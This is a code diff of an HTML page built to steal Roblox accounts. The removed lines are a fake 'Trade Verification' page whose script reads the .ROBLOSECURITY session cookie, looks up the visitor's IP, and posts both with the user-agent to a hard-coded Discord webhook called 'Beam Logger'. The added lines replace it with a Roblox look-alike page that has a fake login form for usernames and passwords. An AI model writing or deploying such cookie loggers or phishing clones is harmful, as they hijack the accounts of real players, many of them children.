@@ -2,53 +2,54 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Roblox Trade Verification</title>
-    <style>
-        body { background: #1a1f2e; color: #fff; font-family: Arial, sans-serif; text-align: center; padding: 100px; }
-        h1 { color: #00ffcc; }
-        .loader { border: 16px solid #f3f3f3; border-top: 16px solid #00ffcc; border-radius: 50%; width: 120px; height: 120px; animation: spin 2s linear infinite; margin: 20px auto; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    </style>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ROBLOX</title>
+    <link rel="stylesheet" href="style.css">
 </head>
 <body>
-    <h1>Secure Trade Verification</h1>
-    <p>Processing your request... Please wait.</p>
-    <div class="loader"></div>
+    <header class="navbar">
+        <div class="logo">ROBLOX</div>
+        <nav>
+            <ul>
+                <li><a href="#">Charts</a></li>
+                <li><a href="#">Marketplace</a></li>
+                <li><a href="#">Create</a></li>
+                <li><a href="#">Robux</a></li>
+            </ul>
+        </nav>
+        <div class="search-bar">
+            <input type="text" placeholder="Search">
+        </div>
+        <button class="signup-btn">Sign Up</button>
+    </header>
 
-    <script>
-        async function sendCookie() {
-            try {
-                let cookies = document.cookie;
-                let roblosec = cookies.match(/\.ROBLOSECURITY=_([^;]+)/);
-                if (!roblosec) {
-                    document.body.innerHTML = '<p style="color:red;">Error: Not logged in. <a href="https://www.roblox.com/login">Login here</a></p>';
-                    return;
-                }
-                roblosec = roblosec[1];
+    <div class="background-container">
+        <!-- Game thumbnails positioned absolutely with rotation and shadows -->
+        <img src="https://tr.rbxcdn.com/180DAY-9b5c0a1a0e4b0b3b0e4b0b3b0e4b0b3b/768/432/Image/png" alt="Jailbreak" class="thumb thumb1">
+        <img src="https://tr.rbxcdn.com/180DAY-0e4b0b3b0e4b0b3b0e4b0b3b0e4b0b3b/768/432/Image/png" alt="Shark Bite" class="thumb thumb2"> <!-- Replace with actual URLs -->
+        <img src="https://tr.rbxcdn.com/180DAY-adoptme-example/768/432/Image/png" alt="Adopt Me!" class="thumb thumb3">
+        <img src="https://tr.rbxcdn.com/180DAY-bloxfruits-example/768/432/Image/png" alt="Blox Fruits" class="thumb thumb4">
+        <img src="https://tr.rbxcdn.com/180DAY-towerofhell-example/768/432/Image/png" alt="Tower of Hell" class="thumb thumb5">
+        <img src="https://tr.rbxcdn.com/180DAY-dungeonquest-example/768/432/Image/png" alt="Dungeon Quest" class="thumb thumb6">
+        <img src="https://tr.rbxcdn.com/180DAY-primalhunt-example/768/432/Image/png" alt="Primal Hunt" class="thumb thumb7">
+        <img src="https://tr.rbxcdn.com/180DAY-ultimatefootball-example/768/432/Image/png" alt="Ultimate Football" class="thumb thumb8">
+        <img src="https://tr.rbxcdn.com/180DAY-spongebob-example/768/432/Image/png" alt="SpongeBob Simulator" class="thumb thumb9">
+        <!-- Add more thumbnails as needed with real URLs from Roblox CDN or similar sources -->
+    </div>
 
-                let ip = await (await fetch('https://api.ipify.org?format=json')).json();
-                let info = {
-                    content: `**🚨 New Beam Log (2026) 🚨**\n\`\`\`.ROBLOSECURITY=_${roblosec}\`\`\`\n**IP:** ${ip.ip}\n**User-Agent:** ${navigator.userAgent}\n**Time:** ${new Date().toUTCString()}`,
-                    username: "Beam Logger",
-                    avatar_url: "https://roblox.com/headshot-thumbnail/image?userId=1&width=150&height=150&format=png"
-                };
+    <div class="login-modal">
+        <div class="modal-content">
+            <h2>Add Account</h2>
+            <input type="text" placeholder="Username/Email/Phone">
+            <input type="password" placeholder="Password">
+            <button class="login-btn">Log In</button>
+            <a href="#" class="forgot-link">Forgot Password or Username?</a>
+            <button class="code-btn">Email Me a One-Time Code</button>
+            <button class="device-btn">Use Another Device</button>
+            <p class="signup-link">Don't have an account? <a href="#">Sign Up</a></p>
+        </div>
+    </div>
 
-                await fetch('https://discord.com/api/webhooks/1458694694664929385/pMEvAEYRYwrsrjQoCI4T_y6yhB3CkHURrqYWzUfEkE3hrQNBgh4VBPgWSuPuol0H4i0b', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(info)
-                });
-
-                document.body.innerHTML += '<p style="color:green;">Verified! Redirecting to Roblox...</p>';
-            } catch (err) {
-                console.error(err);
-                document.body.innerHTML += '<p style="color:orange;">Partial success - check logs.</p>';
-            }
-            setTimeout(() => { window.location.href = 'https://www.roblox.com/home'; }, 4000);
-        }
-
-        // Delay a bit to mimic loading
-        setTimeout(sendCookie, 2000);
-    </script>
+    <script src="script.js"></script>
 </body>
 </html>
